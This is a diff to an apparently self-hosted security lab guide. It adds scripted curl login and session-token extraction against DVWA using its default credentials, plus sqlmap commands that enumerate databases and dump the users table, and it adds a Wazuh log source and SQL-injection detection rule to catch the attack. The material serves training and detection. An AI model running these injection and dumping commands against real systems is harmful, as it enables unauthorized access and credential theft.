@@ -27,29 +27,40 @@ Visit `http://192.168.56.21` in Kali's browser, log in
    point is confirmed.
 
 2. **Automate extraction with sqlmap**, pointing at the vulnerable
-   parameter (grab your session cookie from the browser first):
+   parameter. Extract your `PHPSESSID` directly in Kali (or copy it from
+   browser DevTools → Application/Storage → Cookies):
    ```bash
+   TOKEN=$(curl -s -c /tmp/dvwa.cookies http://192.168.56.21/login.php | grep -oP "user_token' value='\K[^']+")
+   curl -s -b /tmp/dvwa.cookies -c /tmp/dvwa.cookies -L -d "username=admin&password=password&Login=Login&user_token=${TOKEN}" http://192.168.56.21/login.php > /dev/null
+   PHPSESSID=$(grep PHPSESSID /tmp/dvwa.cookies | awk '{print $7}')
+   echo "PHPSESSID=$PHPSESSID"
+
    sqlmap -u "http://192.168.56.21/vulnerabilities/sqli/?id=1&Submit=Submit#" \
-     --cookie="PHPSESSID=<your_session_id>; security=low" \
-     --dbs
+     --cookie="PHPSESSID=${PHPSESSID}; security=low" \
+     --batch --dbs
    ```
 
 3. **Dump a table** once you've identified the database:
    ```bash
    sqlmap -u "http://192.168.56.21/vulnerabilities/sqli/?id=1&Submit=Submit#" \
-     --cookie="PHPSESSID=<your_session_id>; security=low" \
-     -D dvwa -T users --dump
+     --cookie="PHPSESSID=${PHPSESSID}; security=low" \
+     --batch -D dvwa -T users --dump
    ```
 
 ## What Wazuh should show
 
-- DVWA's Apache access logs need to be added as a log source
-  (`/var/log/apache2/access.log`) in `ossec.conf` on the target — add
-  this via the `wazuh-agent.yml` playbook's `localfile` block, or
-  manually for now.
-- Wazuh's built-in web attack rules (`web,attack,` group, e.g. rule
-  **31103** family for SQL injection signatures in access logs) should
-  fire when sqlmap's payloads hit the access log.
+- `Vagrantfile` mounts DVWA's container Apache logs to `/var/log/dvwa-apache`
+  on `dvwa-host`. Add that file as a `<localfile>` source in
+  `/var/ossec/etc/ossec.conf` on `dvwa-host` and restart `wazuh-agent`:
+  ```xml
+  <localfile>
+    <log_format>apache</log_format>
+    <location>/var/log/dvwa-apache/access.log</location>
+  </localfile>
+  ```
+- Wazuh's built-in web attack rule **31103** (`SQL injection attempt.`,
+  level 7, `sql_injection` / `web,accesslog,attack` groups, MITRE `T1190`)
+  fires when `sqlmap` or manual SQLi payloads hit the access log.
 - If nothing fires: this usually means the access log isn't being
   shipped yet, not that the attack failed — check `ossec.conf` on the
   target first. This is a common and useful early lesson in log source
